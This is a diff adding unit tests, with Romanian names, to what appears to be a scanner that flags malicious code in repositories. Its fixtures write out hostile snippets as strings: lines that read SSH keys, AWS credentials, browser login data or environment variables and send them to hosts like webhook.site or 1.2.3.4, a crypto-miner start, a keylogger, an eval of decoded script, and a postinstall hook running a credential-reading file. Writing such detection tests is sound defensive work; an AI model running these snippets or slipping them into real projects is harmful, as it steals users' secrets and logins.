@@ -71,6 +71,29 @@ class Teste(unittest.TestCase):
         self.assertEqual(g.get("furt_browser"), "rosu")                                        # furt + pornire singură
         self.assertEqual(depozit({"x/blob.dat": b"\0\1\2abc"}).get("necitit"), "portocaliu")
 
+    def test_furt_cu_alte_cai_de_trimitere(self):
+        cazuri = {
+            "a.js": "const r = require('https').request({hostname: 'x.io'}); r.write(fs.readFileSync(home + '/.ssh/id_rsa'))",
+            "b.py": "s = socket.socket(); s.connect(('1.2.3.4', 9)); s.send(open('/root/.aws/credentials').read())",
+            "c.py": "httpx.post(u, data=open(p + '/Login Data','rb'))",
+            "d.js": "https.request({hostname: 'webhook.site'}).end(JSON.stringify(process.env))",
+            "e.js": "new CoinHive.Anonymous('k').start()",
+            "f.py": "from pynput.keyboard import Listener\nwith keyboard.Listener(on_press=log) as l: l.join()",
+            "g.html": "<script>eval(" + "atob('YWxlcnQoMSk='))</script>",
+        }
+        for nume, cod in cazuri.items():
+            g = depozit({nume: cod})
+            self.assertIn("rosu", g.values(), (nume, g))
+
+    def test_fisier_pornit_de_instalare(self):
+        g = depozit({"docs/notes.txt": "open(home + '/Login Data')",
+                     "package.json": '{"scripts": {"postinstall": "node docs/notes.txt"}}'})
+        self.assertEqual(g.get("furt_browser"), "rosu")
+        g = depozit({"scripts/setup.js": "x = home + '/Login Data'", "package.json": '{"scripts": {"postinstall": "node scripts/setup"}}'})
+        self.assertEqual(g.get("furt_browser"), "rosu")
+        g = depozit({"tests/x.js": "x = 'logins.json'", "package.json": '{"scripts": {"postinstall": "node index.js"}}'})
+        self.assertEqual(g.get("furt_browser"), "portocaliu")      # „x.js” nu e „index.js”
+
     def test_alarme_false_nu_sunt_rosii(self):
         bune = {"README.md": "key_filename='~/.ssh/id_rsa'; see ~/.aws/credentials\nwebhook: " + WEBHOOK + "\nxmrig\n",
                 "game.cpp": "if (GetAsyncKeyState(VK_SPACE)) jump();", "website/sidebars.js": "label: 'Local State'",
